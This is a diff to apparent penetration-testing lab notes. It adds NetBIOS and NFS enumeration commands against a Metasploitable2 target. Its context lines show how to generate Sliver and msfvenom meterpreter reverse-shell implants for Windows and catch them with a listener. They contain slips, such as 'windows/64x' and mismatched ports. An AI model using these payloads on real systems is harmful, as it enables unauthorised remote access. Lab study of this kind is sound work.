@@ -57,3 +57,13 @@ Custom Payload
 apt install sliver, sliver-server, mtls --lhost <kali_IP> --lport 7575, generate --mtls 192.168.231.159:7575 --os windows --arch amd64 --name virus --save /home/kali/Desktop, python3 -m http.server, download and run on windows, use <ID> to get shell
 Using msfvenom -p windows/64x/meterpreter/reverse_tcp LHOST=<Kali_IP> LPORT=443 -f exe -o name.exe, download on windows, on kali use exploit/multi/handler, set payload windows/64x/meterpreter/reverse_tcp, set LHOST<KALIIP>, set LPORT 4444, run
 ```
+
+```
+NetBIOS Enumeration(Kali, Metasploitable2)
+nmblookup -A <metasploitable_IP>
+nbtscan <metasploitable_IP> <CIDR Value>
+NFS Enumeration
+nmap -sV -p111,2049 <target_IP>
+ls -l /usr/share/nmap/scripts | grep nfs
+```
+
